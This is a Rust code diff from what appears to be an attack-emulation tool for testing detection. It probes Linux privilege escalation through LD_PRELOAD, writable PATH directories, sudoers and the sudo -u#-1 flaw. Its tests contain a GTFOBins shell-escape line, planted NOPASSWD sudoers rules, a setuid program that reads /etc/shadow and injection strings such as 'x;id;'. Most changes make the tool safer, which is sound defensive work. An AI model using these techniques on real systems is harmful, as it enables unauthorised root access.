+                                match append_result {
+                                    Ok(_) => {
+                                        writeln!(
+                                            log,
+                                            "  [APPENDED] test comment to {preload_file} (backup at {backup_path})"
+                                        )
+                                        .unwrap();
+                                        info!(
+                                            "Appended test line to {preload_file} (LD_PRELOAD hijack check)"
+                                        );
+                                        findings.push(format!(
+                                            "{preload_file} append succeeded (would allow LD_PRELOAD hijack)"
+                                        ));
+                                    }
+                                    Err(e) => {
+                                        writeln!(log, "  [FAIL] append to {preload_file} failed: {e}")
+                                            .unwrap();
+                                    }
+                                }
+                            }
+                            Err(e) => {
+                                writeln!(
+                                    log,
+                                    "  [FAIL] backup of {preload_file} failed: {e} (skipping append)"
+                                )
+                                .unwrap();
+                            }
+                        }
+                    } else {
+                        writeln!(log, "  {preload_file} exists but is not writable (expected)")
+                            .unwrap();
+                    }
+                } else {
+                    writeln!(log, "  {preload_file} does not exist").unwrap();
+                }
+
+                // (b) $PATH world-writable directory scan (read-only)
+                writeln!(log, "\n  PATH world-writable directory scan:").unwrap();
+                let path_var = std::env::var("PATH").unwrap_or_default();
+                let mut writable_path_dirs = 0;
+                for dir in path_var.split(':') {
+                    if dir.is_empty() {
+                        continue;
+                    }
+                    if let Ok(meta) = fs::metadata(dir) {
+                        use std::os::unix::fs::PermissionsExt;
+                        let mode = meta.permissions().mode();
+                        if mode & 0o002 != 0 {
+                            writable_path_dirs += 1;
+                            writeln!(log, "  [WRITABLE] {dir} (permissions: {mode:o})").unwrap();
+                        }
+                    }
+                }
+                if writable_path_dirs > 0 {
+                    findings.push(format!(
+                        "{writable_path_dirs} world-writable PATH directories"
+                    ));
+                    info!("[OK] Found {writable_path_dirs} world-writable PATH directories");
+                } else {
+                    writeln!(log, "  No world-writable PATH directories found").unwrap();
+                }
+
+                // (c) Direct /etc/sudoers writability test (read-only)
+                writeln!(log, "\n  Direct /etc/sudoers writability test:").unwrap();
+                if let Ok(meta) = fs::metadata("/etc/sudoers") {
+                    use std::os::unix::fs::PermissionsExt;
+                    let mode = meta.permissions().mode();
+                    if mode & 0o200 != 0 && !unsafe { libc::geteuid() == 0 } {
+                        writeln!(log, "  [CRITICAL] /etc/sudoers is writable by current user")
+                            .unwrap();
+                        findings.push("/etc/sudoers is directly writable".to_string());
+                    } else {
+                        writeln!(log, "  /etc/sudoers permissions: {mode:o} (not writable by current non-root user)").unwrap();
+                    }
+                } else {
+                    writeln!(log, "  Could not read /etc/sudoers metadata").unwrap();
+                }
+
+                info!("[OK] LD_PRELOAD/PATH/sudoers hijack checks completed");
+            }
+
             // Summary
             writeln!(
                 log,
@@ -2492,100 +2664,74 @@ impl AttackTechnique for PrivilegeEscalationExploit {
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
             info!("Starting privilege escalation exploitation cleanup");
+            // A cron file, /etc/ld.so.preload, unit file or log not put back
+            // is an Err, not a warning (val110 G-1 audit).
+            let mut problems: Vec<String> = Vec::new();
 
-            for artifact in artifacts {
-                // Handle systemd service cleanup
-                if artifact.starts_with("systemd:started:") {
-                    let service_name = artifact.trim_start_matches("systemd:started:");
-                    info!("Stopping systemd service: {service_name}");
-
-                    let stop_result = Command::new("systemctl")
-                        .args(["stop", service_name])
-                        .output()
-                        .await;
-
-                    match stop_result {
-                        Ok(output) if output.status.success() => {
-                            info!("[OK] Stopped systemd service: {service_name}");
-                        }
-                        Ok(_) => {
-                            warn!("Failed to stop systemd service: {service_name} (may already be stopped)");
-                        }
-                        Err(e) => {
-                            warn!("Error stopping systemd service: {e}");
-                        }
+            // The service stops before its unit file goes.
+            for service in artifacts.iter().filter_map(|a| a.strip_prefix("systemd:started:")) {
+                info!("Stopping systemd service: {service}");
+                match Command::new("systemctl").args(["stop", service]).output().await {
+                    Ok(output) if output.status.success() => {
+                        info!("[OK] Stopped systemd service: {service}");
                     }
-                } else if let Some(rest) = artifact.strip_prefix("cron_append:") {
-                    // Format: cron_append:<cron_file>:<backup_path>
-                    let parts: Vec<&str> = rest.splitn(2, ':').collect();
-                    if parts.len() == 2 {
-                        let cron_file = parts[0];
-                        let backup_path = parts[1];
-                        info!(
-                            "Restoring {cron_file} from backup {backup_path} (T1068 cron exploit cleanup)"
-                        );
-                        if Path::new(backup_path).exists() {
-                            match fs::copy(backup_path, cron_file) {
-                                Ok(_) => {
-                                    info!("[OK] Restored {cron_file} from backup");
-                                    let _ = fs::remove_file(backup_path);
-                                }
-                                Err(e) => {
-                                    warn!("Failed to restore {cron_file} from backup: {e}");
-                                }
-                            }
-                        } else {
-                            warn!("Backup {backup_path} missing - leaving {cron_file} as-is");
-                        }
+                    Ok(_) => {
+                        warn!("Failed to stop systemd service: {service} (may already be stopped)");
                     }
-                } else if artifact.starts_with("systemd:") {
-                    let service_file = artifact.trim_start_matches("systemd:");
-                    info!("Removing systemd service file: {service_file}");
-
-                    if Path::new(service_file).exists() {
-                        match fs::remove_file(service_file) {
-                            Ok(_) => {
-                                info!("[OK] Removed systemd service file: {service_file}");
-
-                                // Daemon-reload after removing service file
-                                let reload_result = Command::new("systemctl")
-                                    .arg("daemon-reload")
-                                    .output()
-                                    .await;
-
-                                match reload_result {
-                                    Ok(output) if output.status.success() => {
-                                        info!("[OK] Executed systemctl daemon-reload after service removal");
-                                    }
-                                    Ok(_) => {
-                                        warn!("daemon-reload failed after service removal");
-                                    }
-                                    Err(e) => {
-                                        warn!("Error executing daemon-reload: {e}");
-                                    }
-                                }
-                            }
-                            Err(e) => {
-                                warn!("Failed to remove systemd service file {service_file}: {e}");
-                            }
-                        }
-                    } else {
-                        info!(
-                            "Systemd service file {service_file} does not exist (already removed)"
-                        );
-                    }
-                }
-                // Handle log file cleanup
-                else if Path::new(artifact).exists() && artifact.ends_with(".log") {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("[OK] Removed log file: {artifact}"),
-                        Err(e) => warn!("Failed to remove log file {artifact}: {e}"),
-                    }
+                    Err(e) => warn!("Error stopping systemd service: {e}"),
                 }
             }
 
+            for artifact in artifacts {
+                if artifact.starts_with("systemd:started:") {
+                    continue;
+                } else if let Some(cron_file) = artifact.strip_prefix("cron_file:") {
+                    // This run's own beacon file (val110 PKC-05)
+                    if let Err(e) = remove_artifacts(&[cron_file]) {
+                        problems.push(format!("cron file not removed: {e}"));
+                    }
+                } else if let Some(rest) = artifact.strip_prefix("ld_preload_append:") {
+                    // Format: ld_preload_append:<preload_file>:<backup_path>
+                    if let Some((preload_file, backup_path)) = rest.split_once(':') {
+                        info!(
+                            "Restoring {preload_file} from backup {backup_path} (T1068 LD_PRELOAD hijack check cleanup)"
+                        );
+                        match restore_saved(Path::new(backup_path), Path::new(preload_file)) {
+                            Ok(()) => info!("[OK] Restored {preload_file} from backup"),
+                            Err(e) => {
+                                warn!("Failed to restore {preload_file} from backup: {e}");
+                                problems.push(format!("{preload_file} not restored: {e}"));
+                            }
+                        }
+                    }
+                } else if let Some(image) = artifact.strip_prefix("docker_image:") {
+                    if let Err(e) = remove_pulled_image(image).await {
+                        problems.push(e);
+                    }
+                } else if let Some(service_file) = artifact.strip_prefix("systemd:") {
+                    info!("Removing systemd service file: {service_file}");
+                    if let Err(e) = remove_artifacts(&[service_file]) {
+                        problems.push(format!("systemd unit not removed: {e}"));
+                    }
+                    // Daemon-reload after removing service file
+                    match Command::new("systemctl").arg("daemon-reload").output().await {
+                        Ok(output) if output.status.success() => {
+                            info!("[OK] Executed systemctl daemon-reload after service removal");
+                        }
+                        Ok(_) => warn!("daemon-reload failed after service removal"),
+                        Err(e) => warn!("Error executing daemon-reload: {e}"),
+                    }
+                } else if let Err(e) = remove_artifacts(&[artifact]) {
+                    // The log file
+                    problems.push(e);
+                }
+            }
+
+            if !problems.is_empty() {
+                return Err(problems.join("; "));
+            }
             info!("[OK] Privilege escalation exploitation cleanup completed");
-            info!("Note: Sudo command tests and Docker container runs are one-shot and don't require cleanup");
+            info!("Note: Sudo command tests and Docker container runs are one-shot; an image the run pulled is removed");
             Ok(())
         })
     }
@@ -2632,6 +2778,7 @@ impl AttackTechnique for SudoUnsignedIntegerEscalation {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -2651,13 +2798,8 @@ impl AttackTechnique for SudoUnsignedIntegerEscalation {
                 .to_lowercase()
                 == "true";
 
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_sudo_exploit.log".to_string())
-                .clone();
-
-            let artifacts = vec![log_file.clone()];
+            let requested_log = config.parameters.get("log_file").cloned();
+            let default_log = "/tmp/signalbench_sudo_exploit.log";
 
             if dry_run {
                 info!("[DRY RUN] Would attempt sudo unsigned integer privilege escalation");
@@ -2669,14 +2811,15 @@ impl AttackTechnique for SudoUnsignedIntegerEscalation {
                     technique_id: self.info().id,
                     success: true,
                     message: "DRY RUN: Would test sudo unsigned integer vulnerability".to_string(),
-                    artifacts,
+                    artifacts: vec![requested_log.unwrap_or_else(|| default_log.to_string())],
                     cleanup_required: false,
                 });
             }
 
             // Create log file
-            let mut log_file_handle =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            let (log_file, mut log_file_handle) =
+                RunLog::create(requested_log.as_deref(), default_log)?;
+            let artifacts = vec![log_file];
 
             writeln!(
                 log_file_handle,
@@ -2739,18 +2882,15 @@ impl AttackTechnique for SudoUnsignedIntegerEscalation {
                     writeln!(log_file_handle, "STDOUT: {stdout}").unwrap();
                     writeln!(log_file_handle, "STDERR: {stderr}").unwrap();
 
-                    if exit_code == 0 && stdout.contains("uid=0") {
+                    let verdict = classify_sudo_uid_response(exit_code, &stdout, &stderr);
+                    if verdict == SudoUidVerdict::Vulnerable {
                         writeln!(
                             log_file_handle,
                             "CRITICAL: sudo -u#-1 vulnerability EXPLOITED! Gained root privileges"
                         )
                         .unwrap();
                         test_results.push("VULNERABLE to -u#-1".to_string());
-                    } else if stderr.contains("not allowed")
-                        || stderr.contains("permission denied")
-                        || stderr.contains("password is required")
-                        || stderr.contains("no tty present")
-                    {
+                    } else if verdict == SudoUidVerdict::Protected {
                         writeln!(
                             log_file_handle,
                             "SECURE: sudo properly blocked -u#-1 attempt"
@@ -2799,14 +2939,11 @@ impl AttackTechnique for SudoUnsignedIntegerEscalation {
                         writeln!(log_file_handle, "STDOUT: {stdout}").unwrap();
                         writeln!(log_file_handle, "STDERR: {stderr}").unwrap();
 
-                        if exit_code == 0 && stdout.contains("uid=0") {
+                        let verdict = classify_sudo_uid_response(exit_code, &stdout, &stderr);
+                        if verdict == SudoUidVerdict::Vulnerable {
                             writeln!(log_file_handle, "CRITICAL: sudo -u#4294967295 vulnerability EXPLOITED! Gained root privileges").unwrap();
                             test_results.push("VULNERABLE to -u#4294967295".to_string());
-                        } else if stderr.contains("not allowed")
-                            || stderr.contains("permission denied")
-                            || stderr.contains("password is required")
-                            || stderr.contains("no tty present")
-                        {
+                        } else if verdict == SudoUidVerdict::Protected {
                             writeln!(
                                 log_file_handle,
                                 "SECURE: sudo properly blocked -u#4294967295 attempt"
@@ -2862,15 +2999,258 @@ impl AttackTechnique for SudoUnsignedIntegerEscalation {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
+    }
+}
+
+#[cfg(test)]
+mod val110_tests {
+    use super::*;
+
+    /// val110 PKC-05: the beacon could run whatever the sinkhole served, as root.
+    #[test]
+    fn the_cron_beacon_never_fires_and_never_pipes_to_a_shell() {
+        let line = cron_beacon_line("10.99.0.20", "f88038a9");
+        let fields: Vec<&str> = line.split_whitespace().collect();
+        assert_eq!(&fields[..5], ["0", "0", "31", "2", "*"], "31 February never comes");
+        assert!(!line.contains("| sh") && !line.contains("|sh"), "{line}");
+        assert!(line.contains("-o /dev/null"), "{line}");
+        assert!(line.ends_with("# signalbench-f88038a9\n"));
+    }
+
+    /// val110 PKC-04: the account had the published password 'password'
+    /// (execute's own fallback is pinned by accounts'
+    /// a_test_account_gets_a_random_password_unless_one_is_given).
+    #[test]
+    fn test_accounts_get_a_random_password() {
+        let a = account_password(None);
+        let b = account_password(None);
+        assert_ne!(a, b);
+        assert!(a.len() >= 24 && a != "password");
+        let info = LocalAccountCreation {}.info();
+        let p = info.parameters.iter().find(|p| p.name == "password").unwrap();
+        assert!(p.default.is_none(), "no published default password");
+    }
+
+    /// S2: cleanup copied every file it found in a directory anyone could
+    /// have made into /etc/sudoers.d.  It copies nothing back, whatever is in
+    /// the backup directory, and the backup is a directory of the run's own.
+    #[test]
+    fn sudoers_cleanup_never_installs_what_is_in_the_backup_directory() {
+        let from = tempfile::tempdir().unwrap();
+        fs::write(from.path().join("10-admin"), "alice ALL=(ALL) ALL\n").unwrap();
+        std::os::unix::fs::symlink("/etc/shadow", from.path().join("link")).unwrap();
+        let base = from.path().join("signalbench_sudoers_backup");
+        fs::create_dir(&base).unwrap();
+        fs::write(base.join("zz"), "nobody ALL=(ALL) NOPASSWD: ALL\n").unwrap();
+        let dir = private_run_dir(base.to_str().unwrap()).unwrap();
+        assert!(!Path::new(&dir).join("zz").exists(), "not the planted directory");
+        assert_eq!(back_up_sudoers_d(from.path(), Path::new(&dir)).unwrap(), 1);
+        use std::os::unix::fs::MetadataExt;
+        let saved = fs::symlink_metadata(Path::new(&dir).join("10-admin")).unwrap();
+        assert_eq!(saved.mode() & 0o777, 0o600);
+        // cleanup with a planted file in the backup directory: the rule and
+        // the directory go, and sudoers.d gets nothing
+        let etc = tempfile::tempdir().unwrap();
+        fs::write(etc.path().join("10-admin"), "alice ALL=(ALL) ALL\n").unwrap();
+        let rule = etc.path().join("99-signalbench-test").to_string_lossy().into_owned();
+        fs::write(&rule, SUDOERS_HEADER).unwrap();
+        fs::write(Path::new(&dir).join("zz"), "nobody ALL=(ALL) NOPASSWD: ALL\n").unwrap();
+        sudoers_cleanup(&rule, &[format!("backup:{dir}"), rule.clone()]).unwrap();
+        let left: Vec<_> = fs::read_dir(etc.path()).unwrap().flatten().map(|e| e.file_name()).collect();
+        assert_eq!(left, ["10-admin"]);
+        assert!(!Path::new(&dir).exists());
+        // a rule that cannot be removed is an Err (a directory stands in)
+        fs::create_dir_all(Path::new(&rule).join("x")).unwrap();
+        fs::set_permissions(&rule, std::os::unix::fs::PermissionsExt::from_mode(0o500)).unwrap();
+        let r = sudoers_cleanup(&rule, std::slice::from_ref(&rule));
+        fs::set_permissions(&rule, std::os::unix::fs::PermissionsExt::from_mode(0o700)).unwrap();
+        if unsafe { libc::geteuid() } != 0 {
+            assert!(r.unwrap_err().contains("not removed"));
+        }
+    }
+
+    /// S10: www-data had python3 as root, and the target NOPASSWD: ALL, for
+    /// as long as the run lasted.  In force are only commands that do nothing.
+    #[test]
+    fn the_sudoers_rules_in_force_grant_nothing_worth_having() {
+        let text = sudoers_rules("alice");
+        assert_eq!(text.lines().next(), Some(SUDOERS_HEADER));
+        let in_force: Vec<&str> = text.lines().filter(|l| !l.starts_with('#')).collect();
+        assert_eq!(in_force.len(), 2, "{text}");
+        for rule in &in_force {
+            let commands = rule.split("NOPASSWD:").nth(1).unwrap();
+            for c in commands.split(',').map(str::trim) {
+                assert!(
+                    matches!(c.rsplit('/').next().unwrap(), "id" | "whoami" | "true") && c.starts_with('/'),
+                    "{rule}"
+                );
+            }
+        }
+        // what detection content looks for is still in the file
+        assert!(text.contains("# alice ALL=(ALL) NOPASSWD: ALL\n"));
+        assert!(text.contains("# www-data ALL=(root) NOPASSWD: /usr/bin/python3\n"));
+        // and visudo, where there is one, takes it
+        let dir = tempfile::tempdir().unwrap();
+        let file = dir.path().join("rules");
+        fs::write(&file, &text).unwrap();
+        if let Ok(out) = crate::utils::subprocess::StdCommand::new("visudo").args(["-c", "-f"]).arg(&file).output() {
+            assert!(out.status.success(), "{}", String::from_utf8_lossy(&out.stderr));
+        }
+        assert!(is_our_sudoers_file(&file));
+        fs::write(&file, "alice ALL=(ALL) ALL\n").unwrap();
+        assert!(!is_our_sudoers_file(&file), "an administrator's file is not ours to replace");
+    }
+
+    /// S9: the setuid-root test program printed root's password hash to
+    /// anyone who ran it.
+    #[test]
+    fn the_suid_test_program_never_prints_what_it_read() {
+        assert!(SUID_TEST_SOURCE.contains("fopen(\"/etc/shadow\""));
+        for line in SUID_TEST_SOURCE.lines().filter(|l| l.contains("printf")) {
+            assert!(!line.contains("buffer"), "{line}");
+        }
+        let dir = tempfile::tempdir().unwrap();
+        let src = dir.path().join("t.c");
+        fs::write(&src, SUID_TEST_SOURCE.replace("/etc/shadow", dir.path().join("secret").to_str().unwrap())).unwrap();
+        fs::write(dir.path().join("secret"), "root:$y$HASH:20000::::::\n").unwrap();
+        let bin = dir.path().join("t");
+        let gcc = crate::utils::subprocess::StdCommand::new("gcc").arg("-o").arg(&bin).arg(&src).output();
+        if !gcc.is_ok_and(|o| o.status.success()) {
+            eprintln!("no gcc here: only the source is checked");
+            return;
+        }
+        let out = crate::utils::subprocess::StdCommand::new(&bin).output().unwrap();
+        let text = String::from_utf8_lossy(&out.stdout);
+        assert!(out.status.success() && text.contains("Read 25 bytes"), "{text}");
+        assert!(!text.contains("HASH") && !text.contains("root:"), "{text}");
+        assert!(text.contains(&format!("Effective UID: {}", unsafe { libc::geteuid() })), "{text}");
+    }
+
+    /// T1068 ran any NOPASSWD command whose line contained "id" or "ls".
+    #[test]
+    fn only_system_programs_that_change_nothing_are_tried_through_sudo() {
+        for ok in ["/usr/bin/id", "/bin/ls -la /root", "/usr/bin/cat /etc/hostname", "/bin/true"] {
+            assert!(harmless_sudo_command(ok), "{ok}");
+        }
+        for no in [
+            "/opt/app/invalidate-cache", "/usr/local/sbin/tools.sh", "/home/bob/bin/id",
+            "/usr/bin/systemctl restart validator", "/bin/cat /var/log/*", "id", "",
+        ] {
+            assert!(!harmless_sudo_command(no), "{no}");
+        }
+    }
+
+    /// v1.10 rc 2, ACC-3: what was taken from a `sudo -l` line began with
+    /// its tag, "NOPASSWD: /usr/bin/id", and was never run.
+    #[test]
+    fn nopasswd_commands_are_read_from_what_sudo_prints() {
+        let sudo_l = "Matching Defaults entries for alice on web1:\n    \
+             env_reset, secure_path=/usr/local/sbin\\:/usr/local/bin\\:/usr/sbin\n\n\
+             User alice may run the following commands on web1:\n    \
+             (ALL : ALL) ALL\n    \
+             (root) NOPASSWD: /usr/bin/id, /usr/bin/ls -la /root, /opt/app/run --port 80:81\n    \
+             (ALL) NOPASSWD: ALL\n    \
+             (www-data : www-data) SETENV: NOPASSWD: /usr/bin/whoami \"\"\n    \
+             (root) /usr/bin/cat /etc/shadow, NOPASSWD: NOEXEC: /bin/true, PASSWD: /usr/bin/pwd\n";
+        assert_eq!(
+            nopasswd_commands(sudo_l),
+            ["/usr/bin/id", "/usr/bin/ls -la /root", "/opt/app/run --port 80:81", "/usr/bin/whoami", "/bin/true"]
+        );
+        let run: Vec<String> =
+            nopasswd_commands(sudo_l).into_iter().filter(|c| harmless_sudo_command(c)).collect();
+        assert_eq!(run, ["/usr/bin/id", "/usr/bin/ls -la /root", "/usr/bin/whoami", "/bin/true"]);
+    }
+
+    /// v1.10 rc 2, ACC-1: any setuid file named env, find, perl ... below
+    /// /usr/local/bin was run by root, whoever had put it there.
+    #[test]
+    fn a_setuid_program_another_user_can_change_is_never_run() {
+        use std::os::unix::fs::PermissionsExt;
+        // root's own: the published line, quoted
+        assert_eq!(gtfobin_line("/usr/bin/env").unwrap().unwrap(), "timeout 1 /usr/bin/env /bin/sh -p -c id");
+        assert!(gtfobin_line("/usr/bin/passwd").is_none());
+        let d = tempfile::tempdir().unwrap();
+        for (dir, mode) in [("open", 0o777), ("group", 0o2775), ("own", 0o755), ("x;id;", 0o777)] {
+            let dir = d.path().join(dir);
+            fs::create_dir(&dir).unwrap();
+            fs::set_permissions(&dir, fs::Permissions::from_mode(mode)).unwrap();
+            let plant = dir.join("env");
+            fs::write(&plant, "#!/bin/sh\nid\n").unwrap();
+            fs::set_permissions(&plant, fs::Permissions::from_mode(0o4755)).unwrap();
+            let line = gtfobin_line(plant.to_str().unwrap()).unwrap();
+            // as root the file of the "own" directory is root's alone
+            let roots = mode == 0o755 && unsafe { libc::geteuid() } == 0;
+            assert_eq!(line.is_ok(), roots, "{mode:o}: {line:?}");
+        }
+        // root's own program, by a path another user can lead elsewhere
+        let link = d.path().join("open/link");
+        std::os::unix::fs::symlink("/usr/bin", &link).unwrap();
+        let line = gtfobin_line(link.join("env").to_str().unwrap()).unwrap();
+        assert!(line.unwrap_err().contains("another user can change"));
+    }
+
+    /// v1.10 rc 2, ACC-4: "[OK] Sudo access granted", "[OK] SSH keys
+    /// generated" and "[OK] Set setcap" stood in results without the step.
+    #[test]
+    fn a_step_that_failed_is_not_ok_in_the_result() {
+        let done = account_message("sbtest", &Ok(()), &Ok(()), &Ok(()));
+        assert!(done.starts_with("Successfully created") && !done.contains("[FAIL]"), "{done}");
+        let no = |why: &str| Err::<(), String>(why.to_string());
+        for (group, keys) in [(no("no group"), Ok(())), (Ok(()), no("ssh-keygen not run"))] {
+            let m = account_message("sbtest", &group, &keys, &Ok(()));
+            assert!(m.starts_with("[PARTIAL] ") && m.matches("[FAIL]").count() == 1, "{m}");
+            assert_eq!(m.contains("[OK] Sudo access granted"), group.is_ok(), "{m}");
+            assert_eq!(m.contains("[OK] SSH keys generated"), keys.is_ok(), "{m}");
+        }
+        assert_eq!(step_line("Set setcap", &no("setcap not run")), "[FAIL] Set setcap: setcap not run");
+        // and the fixed text is gone from both results
+        let source = include_str!("privilege_escalation.rs");
+        let code = &source[..source.find("mod val110_tests").unwrap()];
+        for claim in ["Verified SUID bit set", "Set setcap", "Sudo access granted", "SSH keys generated in"] {
+            assert!(!code.contains(&format!("[OK] {claim}")), "{claim}");
+        }
+    }
+
+    /// v1.10 rc 2, ACC-5: with SUDO_USER=CORP\\alice T1548.003 failed with
+    /// its default parameters.
+    #[test]
+    fn a_sudo_user_that_is_no_plain_name_is_not_the_default_target() {
+        assert_eq!(default_sudoers_target(Some("alice"), "root"), "alice");
+        for other in ["CORP\\alice", "a b", "x\nroot ALL=(ALL) ALL", "", "root"] {
+            assert_eq!(default_sudoers_target(Some(other), "root"), "root", "{other:?}");
+        }
+    }
+
+    /// val110 PKC-20: as root `sudo -n id -u` is 0 whatever the rule says.
+    #[test]
+    fn sudoers_verification_runs_as_the_target_user() {
+        assert_eq!(default_sudoers_target(Some("alice"), "root"), "alice");
+        assert_eq!(default_sudoers_target(Some("root"), "root"), "root");
+        assert_eq!(default_sudoers_target(None, "bob"), "bob");
+        let (prog, args, is_root) = sudoers_verify_plan("alice");
+        assert_eq!(prog, "runuser");
+        assert_eq!(args, ["-u", "alice", "--", "sudo", "-n", "id", "-u"]);
+        assert!(!is_root);
+        let (_, _, is_root) = sudoers_verify_plan("root");
+        assert!(is_root, "a root target is only a baseline");
+    }
+
+    /// val110 PKC-21: sudo 1.9.16p2 answers "sudo: unknown user #-1", rc 1.
+    #[test]
+    fn a_patched_sudo_is_protected() {
+        assert_eq!(
+            classify_sudo_uid_response(1, "", "sudo: unknown user #-1\n"),
+            SudoUidVerdict::Protected
+        );
+        assert_eq!(
+            classify_sudo_uid_response(0, "uid=0(root) gid=0(root)", ""),
+            SudoUidVerdict::Vulnerable
+        );
+        assert_eq!(
+            classify_sudo_uid_response(127, "", "bash: sudo: command not found"),
+            SudoUidVerdict::Unknown
+        );
     }
 }
